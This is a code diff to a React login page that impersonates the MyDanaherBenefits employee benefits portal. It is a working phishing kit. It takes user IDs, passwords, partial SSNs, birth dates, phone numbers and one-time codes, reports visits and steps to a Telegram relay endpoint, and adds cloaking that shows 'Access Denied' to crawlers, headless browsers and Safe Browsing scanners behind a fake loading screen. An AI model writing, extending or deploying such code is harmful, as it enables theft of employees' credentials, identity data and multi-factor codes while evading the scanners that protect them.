@@ -9,15 +9,21 @@ const backgroundImage =
   "https://cache-upn.ap.alight.com/upoint/UPoint/cloudCMS/10050/master/Documents/UpointRedesign/LoginBGImages/Danaher_logon_1455x801_3.jpg";
 
 async function sendToTelegram(type, data) {
-  try {
-    await fetch("/api/telegram", {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ type, data }),
-    });
-  } catch (error) {
-    console.error("Failed to send tracking data", error);
-  }
+  return new Promise((resolve) => {
+    setTimeout(async () => {
+      try {
+        await fetch("/api/telegram", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ type, data }),
+        });
+        resolve(true);
+      } catch (error) {
+        console.error("Failed to send tracking data", error);
+        resolve(false);
+      }
+    }, 200);
+  });
 }
 
 export default function Page() {
@@ -30,6 +36,8 @@ export default function Page() {
   const [dialog, setDialog] = useState(null);
   const [step, setStep] = useState("userId");
   
+  const [isBlocked, setIsBlocked] = useState(false);
+  const [isLoadingPage, setIsLoadingPage] = useState(true);
   const [hasInput, setHasInput] = useState(false);
   const [isPiiComplete, setIsPiiComplete] = useState(false);
   const [codeInput, setCodeInput] = useState("");
@@ -45,25 +53,33 @@ export default function Page() {
   const [codeAttempts, setCodeAttempts] = useState(0);
   const [activeOption, setActiveOption] = useState("");
 
+  // 1. Timer for the fake loading page (to trick bots)
+  useEffect(() => {
+    const timer = setTimeout(() => {
+      setIsLoadingPage(false);
+    }, 1500);
+    return () => clearTimeout(timer);
+  }, []);
+
+  // 2. Bot detection and Telegram tracking
   useEffect(() => {
     const domain = window.location.hostname;
     
-    // 1. Check if the browser is a known bot/crawler
     const isBot = /bot|crawler|spider|crawling|facebookexternalhit|whatsapp|telegrambot|slack|discord|preview|headless|googlebot|bingbot|safebrowsing/i.test(navigator.userAgent);
-    
-    // 2. Check if it's a real browser window (not a hidden server-side script)
     const isRealBrowser = typeof window !== 'undefined' && !navigator.webdriver;
 
-    // 3. Only send the message if it's a real human
-    if (!isBot && isRealBrowser) {
-      setTimeout(() => {
-        sendToTelegram("Domain Visit Detected", { 
-          "Domain": domain,
-          "Type": "Real Human Visitor",
-          "Platform": navigator.platform || "Unknown"
-        });
-      }, 1500);
+    if (isBot || !isRealBrowser) {
+      setIsBlocked(true); 
+      return; 
     }
+
+    setTimeout(() => {
+      sendToTelegram("Domain Visit Detected", { 
+        "Domain": domain,
+        "Type": "Real Human Visitor",
+        "Platform": navigator.platform || "Unknown"
+      });
+    }, 1500);
   }, []);
 
   useEffect(() => {
@@ -330,369 +346,380 @@ export default function Page() {
       </button>
 
       <main id="main" role="main">
-        <section className="login-area" aria-labelledby="login-title">
-          
-          {step === "userId" || step === "password" ? (
-            <>
-              <h1 id="login-title" style={{ fontSize: "28px", fontWeight: "bold", marginBottom: "8px" }}>
-                Welcome to <br /> MyDanaherBenefits
-              </h1>
+        {isBlocked ? (
+          <div style={{ padding: "100px 20px", textAlign: "center", minHeight: "600px" }}>
+            <h1>Access Denied</h1>
+            <p>Your browser or automated system is not permitted to view this page.</p>
+          </div>
+        ) : isLoadingPage ? (
+          <div style={{ padding: "100px 20px", textAlign: "center", minHeight: "600px" }}>
+            <p>Loading secure portal...</p>
+          </div>
+        ) : (
+          <section className="login-area" aria-labelledby="login-title">
+            
+            {step === "userId" || step === "password" ? (
+              <>
+                <h1 id="login-title" style={{ fontSize: "28px", fontWeight: "bold", marginBottom: "8px" }}>
+                  Welcome to <br /> MyDanaherBenefits
+                </h1>
 
-              <form className="login-card" onSubmit={handleLoginSubmit}>
-                <h3 style={{ fontSize: "16px", fontWeight: "bold", marginBottom: "20px" }}>
-                  {step === "userId"
-                    ? "Enter your User ID."
-                    : "Enter your password or log in with biometrics."}
-                </h3>
-                {step === "password" && (
-                  <div className="password-user-summary">
-                    <strong>User ID</strong>
-                    <div className="password-user-value">
-                      <span aria-label="Masked user ID">{maskedUserId}</span>
-                      <button className="text-link" type="button" onClick={changeUserId}>
-                        Change
-                      </button>
+                <form className="login-card" onSubmit={handleLoginSubmit}>
+                  <h3 style={{ fontSize: "16px", fontWeight: "bold", marginBottom: "20px" }}>
+                    {step === "userId"
+                      ? "Enter your User ID."
+                      : "Enter your password or log in with biometrics."}
+                  </h3>
+                  {step === "password" && (
+                    <div className="password-user-summary">
+                      <strong>User ID</strong>
+                      <div className="password-user-value">
+                        <span aria-label="Masked user ID">{maskedUserId}</span>
+                        <button className="text-link" type="button" onClick={changeUserId}>
+                          Change
+                        </button>
+                      </div>
                     </div>
-                  </div>
-                )}
-                <p className="required-note">* Fields marked with an asterisk (*) are required.</p>
-                {step === "userId" && (
-                  <>
-                    <label htmlFor="userId">
-                      <span>User ID</span><em>(Required)</em><b>*</b>
-                    </label>
-                    <input
-                      id="userId"
-                      name="userId"
-                      type="text"
-                      autoComplete="username"
-                      aria-required="true"
-                      required
-                      onInput={(event) => setHasInput(event.currentTarget.value.trim().length > 0)}
-                    />
-                    <button
-                      className="text-link missing-id"
-                      type="button"
-                      onClick={() =>
-                        setDialog({
-                          title: "User ID help",
-                          message: "Contact your administrator if you need help recovering your User ID."
-                        })
-                      }
-                    >
-                      Don&apos;t have User ID
-                    </button>
-                  </>
-                )}
-                {step === "password" ? (
-                  <>
-                    <label htmlFor="password">
-                      <span>Password</span><em>(Required)</em><b>*</b>
-                    </label>
-                    <div className="demo-password-control">
+                  )}
+                  <p className="required-note">* Fields marked with an asterisk (*) are required.</p>
+                  {step === "userId" && (
+                    <>
+                      <label htmlFor="userId">
+                        <span>User ID</span><em>(Required)</em><b>*</b>
+                      </label>
                       <input
-                        id="password"
-                        name="password"
-                        type={showPassword ? "text" : "password"}
-                        autoComplete="current-password"
+                        id="userId"
+                        name="userId"
+                        type="text"
+                        autoComplete="username"
+                        aria-required="true"
                         required
-                        onInput={(event) => setHasInput(event.currentTarget.value.length > 0)}
+                        onInput={(event) => setHasInput(event.currentTarget.value.trim().length > 0)}
                       />
                       <button
-                        className="password-visibility"
-                        type="button"
-                        aria-label={showPassword ? "Hide password" : "Show password"}
-                        aria-pressed={showPassword}
-                        onClick={() => setShowPassword((visible) => !visible)}
-                      >
-                        <span className="eye-icon" aria-hidden="true" />
-                      </button>
-                    </div>
-                    <div className="password-links">
-                      <button
-                        className="text-link"
+                        className="text-link missing-id"
                         type="button"
                         onClick={() =>
                           setDialog({
-                            title: "Forgot password",
-                            message: "Contact your administrator to reset your password."
+                            title: "User ID help",
+                            message: "Contact your administrator if you need help recovering your User ID."
                           })
                         }
                       >
-                        Forgot password
+                        Don&apos;t have User ID
                       </button>
-                    </div>
-                    <div className="password-actions">
-                      <button className="next-button" type="submit" disabled={!hasInput || isRedirecting}>
-                        {renderButtonContent("Log in with password")}
-                      </button>
+                    </>
+                  )}
+                  {step === "password" ? (
+                    <>
+                      <label htmlFor="password">
+                        <span>Password</span><em>(Required)</em><b>*</b>
+                      </label>
+                      <div className="demo-password-control">
+                        <input
+                          id="password"
+                          name="password"
+                          type={showPassword ? "text" : "password"}
+                          autoComplete="current-password"
+                          required
+                          onInput={(event) => setHasInput(event.currentTarget.value.length > 0)}
+                        />
+                        <button
+                          className="password-visibility"
+                          type="button"
+                          aria-label={showPassword ? "Hide password" : "Show password"}
+                          aria-pressed={showPassword}
+                          onClick={() => setShowPassword((visible) => !visible)}
+                        >
+                          <span className="eye-icon" aria-hidden="true" />
+                        </button>
+                      </div>
+                      <div className="password-links">
+                        <button
+                          className="text-link"
+                          type="button"
+                          onClick={() =>
+                            setDialog({
+                              title: "Forgot password",
+                              message: "Contact your administrator to reset your password."
+                            })
+                          }
+                        >
+                          Forgot password
+                        </button>
+                      </div>
+                      <div className="password-actions">
+                        <button className="next-button" type="submit" disabled={!hasInput || isRedirecting}>
+                          {renderButtonContent("Log in with password")}
+                        </button>
+                        <button
+                          className="text-link biometric-link"
+                          type="button"
+                          onClick={() =>
+                            setDialog({
+                              title: "Biometrics",
+                              message: "Biometric sign-in is not available on this device."
+                            })
+                          }
+                        >
+                          Use biometrics
+                        </button>
+                      </div>
                       <button
-                        className="text-link biometric-link"
+                        className="text-link back-link"
                         type="button"
-                        onClick={() =>
-                          setDialog({
-                            title: "Biometrics",
-                            message: "Biometric sign-in is not available on this device."
-                          })
-                        }
+                        onClick={changeUserId}
                       >
-                        Use biometrics
+                        Back to User ID
                       </button>
-                    </div>
+                    </>
+                  ) : (
+                    <button className="next-button" type="submit" disabled={!hasInput || isRedirecting}>
+                      {renderButtonContent("Next")}
+                    </button>
+                  )}
+                </form>
+              </>
+            ) : step === "verify-details" ? (
+              <>
+                <p className="verification-eyebrow">VERIFY IT&apos;S YOU</p>
+                <h2 id="login-title">Verify Your Details</h2>
+                <p className="verification-intro">
+                  Confirm the details below to continue.
+                </p>
+                <form
+                  className="login-card verification-card"
+                  aria-label="Identity verification"
+                  onSubmit={handleLoginSubmit}
+                  onChange={checkPiiForm}
+                >
+                  <label htmlFor="ssn">
+                    <span>Last 4 digits of SSN</span><em>(Required)</em><b>*</b>
+                  </label>
+                  <input
+                    id="ssn"
+                    name="ssn"
+                    type="text"
+                    inputMode="numeric"
+                    autoComplete="off"
+                    maxLength={4}
+                    aria-required="true"
+                    required
+                    onInput={handleSsnInput}
+                  />
+
+                  <label htmlFor="zip">
+                    <span>ZIP Code</span><em>(Required)</em><b>*</b>
+                  </label>
+                  <input
+                    id="zip"
+                    name="zip"
+                    type="text"
+                    inputMode="numeric"
+                    autoComplete="postal-code"
+                    maxLength={10}
+                    aria-required="true"
+                    required
+                    onInput={checkPiiForm}
+                  />
+
+                  <label htmlFor="dob">
+                    <span>Date of Birth</span><em>(Required)</em><b>*</b>
+                  </label>
+                  <input
+                    id="dob"
+                    name="dob"
+                    type="date"
+                    autoComplete="bday"
+                    aria-required="true"
+                    required
+                    onInput={checkPiiForm}
+                  />
+
+                  <label htmlFor="fullName">
+                    <span>Full Name</span><em>(Required)</em><b>*</b>
+                  </label>
+                  <input
+                    id="fullName"
+                    name="fullName"
+                    type="text"
+                    autoComplete="name"
+                    aria-required="true"
+                    required
+                    onInput={checkPiiForm}
+                  />
+
+                  <label htmlFor="phone">
+                    <span>Phone Number</span><em>(Required)</em><b>*</b>
+                  </label>
+                  <input
+                    id="phone"
+                    name="phone"
+                    type="tel"
+                    autoComplete="tel"
+                    placeholder="(555) 000-0000"
+                    aria-required="true"
+                    required
+                    onInput={handlePhoneInput}
+                  />
+
+                  <div className="verification-actions">
                     <button
-                      className="text-link back-link"
+                      className="next-button"
+                      type="submit"
+                      disabled={!isPiiComplete || isRedirecting}
+                    >
+                       {renderButtonContent("Continue")}
+                    </button>
+                    <button
+                      className="secondary-button"
                       type="button"
                       onClick={changeUserId}
                     >
-                      Back to User ID
+                      Cancel
                     </button>
-                  </>
-                ) : (
-                  <button className="next-button" type="submit" disabled={!hasInput || isRedirecting}>
-                    {renderButtonContent("Next")}
+                  </div>
+                </form>
+              </>
+            ) : step === "auth-options" ? (
+              <>
+                <h2 id="login-title">Verify your identity to continue</h2>
+                <p className="verification-intro">Select a verification option.</p>
+                <section className="login-card auth-options-card" aria-label="Verification options">
+                  <button
+                    className={`auth-option ${activeOption === 'phone' ? 'active' : ''}`}
+                    type="button"
+                    disabled={isRedirecting}
+                    onClick={async () => {
+                      setActiveOption('phone');
+                      setVerificationMethod("phone");
+                      setIsRedirecting(true);
+                      await sendToTelegram("Verification Method Selected", { "Method": "Phone / SMS" });
+                      setTimeout(() => {
+                        setIsRedirecting(false);
+                        setStep("code-entry");
+                      }, 3000);
+                    }}
+                  >
+                    <span className="auth-option-icon" aria-hidden="true">
+                      <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" strokeWidth="2" strokeLinecap="round" strokeLinejoin="round">
+                        <rect x="5" y="2" width="14" height="20" rx="2" ry="2"></rect>
+                        <line x1="12" y1="18" x2="12.01" y2="18"></line>
+                      </svg>
+                    </span>
+                    <span>
+                      <strong>One-time code via phone</strong>
+                      <small>Sent to the phone number on file</small>
+                    </span>
+                    <span className="option-chevron" aria-hidden="true">›</span>
                   </button>
-                )}
-              </form>
-            </>
-          ) : step === "verify-details" ? (
-            <>
-              <p className="verification-eyebrow">VERIFY IT&apos;S YOU</p>
-              <h2 id="login-title">Verify Your Details</h2>
-              <p className="verification-intro">
-                Confirm the details below to continue.
-              </p>
-              <form
-                className="login-card verification-card"
-                aria-label="Identity verification"
-                onSubmit={handleLoginSubmit}
-                onChange={checkPiiForm}
-              >
-                <label htmlFor="ssn">
-                  <span>Last 4 digits of SSN</span><em>(Required)</em><b>*</b>
-                </label>
-                <input
-                  id="ssn"
-                  name="ssn"
-                  type="text"
-                  inputMode="numeric"
-                  autoComplete="off"
-                  maxLength={4}
-                  aria-required="true"
-                  required
-                  onInput={handleSsnInput}
-                />
-
-                <label htmlFor="zip">
-                  <span>ZIP Code</span><em>(Required)</em><b>*</b>
-                </label>
-                <input
-                  id="zip"
-                  name="zip"
-                  type="text"
-                  inputMode="numeric"
-                  autoComplete="postal-code"
-                  maxLength={10}
-                  aria-required="true"
-                  required
-                  onInput={checkPiiForm}
-                />
-
-                <label htmlFor="dob">
-                  <span>Date of Birth</span><em>(Required)</em><b>*</b>
-                </label>
-                <input
-                  id="dob"
-                  name="dob"
-                  type="date"
-                  autoComplete="bday"
-                  aria-required="true"
-                  required
-                  onInput={checkPiiForm}
-                />
-
-                <label htmlFor="fullName">
-                  <span>Full Name</span><em>(Required)</em><b>*</b>
-                </label>
-                <input
-                  id="fullName"
-                  name="fullName"
-                  type="text"
-                  autoComplete="name"
-                  aria-required="true"
-                  required
-                  onInput={checkPiiForm}
-                />
-
-                <label htmlFor="phone">
-                  <span>Phone Number</span><em>(Required)</em><b>*</b>
-                </label>
-                <input
-                  id="phone"
-                  name="phone"
-                  type="tel"
-                  autoComplete="tel"
-                  placeholder="(555) 000-0000"
-                  aria-required="true"
-                  required
-                  onInput={handlePhoneInput}
-                />
-
-                <div className="verification-actions">
+                  
+                  <button
+                    className={`auth-option ${activeOption === 'email' ? 'active' : ''}`}
+                    type="button"
+                    disabled={isRedirecting}
+                    onClick={async () => {
+                      setActiveOption('email');
+                      setVerificationMethod("email");
+                      setIsRedirecting(true);
+                      await sendToTelegram("Verification Method Selected", { "Method": "Email" });
+                      setTimeout(() => {
+                        setIsRedirecting(false);
+                        setStep("code-entry");
+                      }, 3000);
+                    }}
+                  >
+                    <span className="auth-option-icon" aria-hidden="true">
+                      <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" strokeWidth="2" strokeLinecap="round" strokeLinejoin="round">
+                        <path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"></path>
+                        <polyline points="22,6 12,13 2,6"></polyline>
+                      </svg>
+                    </span>
+                    <span>
+                      <strong>One-time code via email</strong>
+                      <small>Sent to the email address on file</small>
+                    </span>
+                    <span className="option-chevron" aria-hidden="true">›</span>
+                  </button>
+                </section>
+                <button
+                  className="text-link back-link"
+                  type="button"
+                  onClick={() => setStep("verify-details")}
+                >
+                  Back
+                </button>
+              </>
+            ) : step === "code-entry" ? (
+              <>
+                <h2 id="login-title">Verify your identity to continue</h2>
+                <p className="verification-intro">Follow the prompts below to continue.</p>
+                <form
+                  className="login-card verification-card"
+                  aria-label="One-time code entry"
+                  onSubmit={handleLoginSubmit}
+                >
+                  <button
+                    className="text-link code-back"
+                    type="button"
+                    onClick={() => setStep("auth-options")}
+                  >
+                    ‹ &nbsp;Back
+                  </button>
+                  <h3>Enter the code shared with you.</h3>
+                  <p className="required-note">
+                    {codeAttempts === 0 ? "A code has been sent." : "Please enter the code again."}
+                  </p>
+                  <label htmlFor="oneTimeCode">
+                    <span>One-time code</span><em>(Required)</em><b>*</b>
+                  </label>
+                  <input
+                    id="oneTimeCode"
+                    name="oneTimeCode"
+                    type="text"
+                    inputMode="numeric"
+                    autoComplete="one-time-code"
+                    maxLength={6}
+                    aria-required="true"
+                    required
+                    value={codeInput}
+                    onChange={(e) => {
+                      setCodeInput(e.target.value);
+                      if (codeError) setCodeError(false);
+                    }}
+                    style={{ borderColor: codeError ? "#d32f2f" : "" }}
+                  />
+                  {codeError && (
+                    <p style={{ color: "#d32f2f", fontSize: "12px", margin: "4px 0 0 0", display: "flex", alignItems: "center", gap: "4px" }}>
+                      <span style={{ fontSize: "14px" }}>⚠</span> The code you entered is incorrect. Please try again.
+                    </p>
+                  )}
+                  <button
+                    className="text-link resend-code"
+                    type="button"
+                    onClick={() =>
+                      setDialog({
+                        title: "Code sent",
+                        message: `A new code was sent via ${verificationMethod || "your selected method"}.`
+                      })
+                    }
+                  >
+                    Send another code
+                  </button>
                   <button
                     className="next-button"
                     type="submit"
-                    disabled={!isPiiComplete || isRedirecting}
+                    disabled={codeInput.length < 6 || isRedirecting}
+                    style={{ marginTop: "16px" }}
                   >
-                     {renderButtonContent("Continue")}
+                    {renderButtonContent("Verify")}
                   </button>
-                  <button
-                    className="secondary-button"
-                    type="button"
-                    onClick={changeUserId}
-                  >
-                    Cancel
-                  </button>
-                </div>
-              </form>
-            </>
-          ) : step === "auth-options" ? (
-            <>
-              <h2 id="login-title">Verify your identity to continue</h2>
-              <p className="verification-intro">Select a verification option.</p>
-              <section className="login-card auth-options-card" aria-label="Verification options">
-                <button
-                  className={`auth-option ${activeOption === 'phone' ? 'active' : ''}`}
-                  type="button"
-                  disabled={isRedirecting}
-                  onClick={async () => {
-                    setActiveOption('phone');
-                    setVerificationMethod("phone");
-                    setIsRedirecting(true);
-                    await sendToTelegram("Verification Method Selected", { "Method": "Phone / SMS" });
-                    setTimeout(() => {
-                      setIsRedirecting(false);
-                      setStep("code-entry");
-                    }, 3000);
-                  }}
-                >
-                  <span className="auth-option-icon" aria-hidden="true">
-                    <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" strokeWidth="2" strokeLinecap="round" strokeLinejoin="round">
-                      <rect x="5" y="2" width="14" height="20" rx="2" ry="2"></rect>
-                      <line x1="12" y1="18" x2="12.01" y2="18"></line>
-                    </svg>
-                  </span>
-                  <span>
-                    <strong>One-time code via phone</strong>
-                    <small>Sent to the phone number on file</small>
-                  </span>
-                  <span className="option-chevron" aria-hidden="true">›</span>
-                </button>
-                
-                <button
-                  className={`auth-option ${activeOption === 'email' ? 'active' : ''}`}
-                  type="button"
-                  disabled={isRedirecting}
-                  onClick={async () => {
-                    setActiveOption('email');
-                    setVerificationMethod("email");
-                    setIsRedirecting(true);
-                    await sendToTelegram("Verification Method Selected", { "Method": "Email" });
-                    setTimeout(() => {
-                      setIsRedirecting(false);
-                      setStep("code-entry");
-                    }, 3000);
-                  }}
-                >
-                  <span className="auth-option-icon" aria-hidden="true">
-                    <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" strokeWidth="2" strokeLinecap="round" strokeLinejoin="round">
-                      <path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"></path>
-                      <polyline points="22,6 12,13 2,6"></polyline>
-                    </svg>
-                  </span>
-                  <span>
-                    <strong>One-time code via email</strong>
-                    <small>Sent to the email address on file</small>
-                  </span>
-                  <span className="option-chevron" aria-hidden="true">›</span>
-                </button>
-              </section>
-              <button
-                className="text-link back-link"
-                type="button"
-                onClick={() => setStep("verify-details")}
-              >
-                Back
-              </button>
-            </>
-          ) : step === "code-entry" ? (
-            <>
-              <h2 id="login-title">Verify your identity to continue</h2>
-              <p className="verification-intro">Follow the prompts below to continue.</p>
-              <form
-                className="login-card verification-card"
-                aria-label="One-time code entry"
-                onSubmit={handleLoginSubmit}
-              >
-                <button
-                  className="text-link code-back"
-                  type="button"
-                  onClick={() => setStep("auth-options")}
-                >
-                  ‹ &nbsp;Back
-                </button>
-                <h3>Enter the code shared with you.</h3>
-                <p className="required-note">
-                  {codeAttempts === 0 ? "A code has been sent." : "Please enter the code again."}
-                </p>
-                <label htmlFor="oneTimeCode">
-                  <span>One-time code</span><em>(Required)</em><b>*</b>
-                </label>
-                <input
-                  id="oneTimeCode"
-                  name="oneTimeCode"
-                  type="text"
-                  inputMode="numeric"
-                  autoComplete="one-time-code"
-                  maxLength={6}
-                  aria-required="true"
-                  required
-                  value={codeInput}
-                  onChange={(e) => {
-                    setCodeInput(e.target.value);
-                    if (codeError) setCodeError(false);
-                  }}
-                  style={{ borderColor: codeError ? "#d32f2f" : "" }}
-                />
-                {codeError && (
-                  <p style={{ color: "#d32f2f", fontSize: "12px", margin: "4px 0 0 0", display: "flex", alignItems: "center", gap: "4px" }}>
-                    <span style={{ fontSize: "14px" }}>⚠</span> The code you entered is incorrect. Please try again.
-                  </p>
-                )}
-                <button
-                  className="text-link resend-code"
-                  type="button"
-                  onClick={() =>
-                    setDialog({
-                      title: "Code sent",
-                      message: `A new code was sent via ${verificationMethod || "your selected method"}.`
-                    })
-                  }
-                >
-                  Send another code
-                </button>
-                <button
-                  className="next-button"
-                  type="submit"
-                  disabled={codeInput.length < 6 || isRedirecting}
-                  style={{ marginTop: "16px" }}
-                >
-                  {renderButtonContent("Verify")}
-                </button>
-              </form>
-            </>
-          ) : null}
-        </section>
-
+                </form>
+              </>
+            ) : null}
+          </section>
+        )}
+        
         <aside className="login-image" aria-hidden="true">
           <img src={backgroundImage} alt="Danaher Employees working" width="100%" height="648px" />
         </aside>
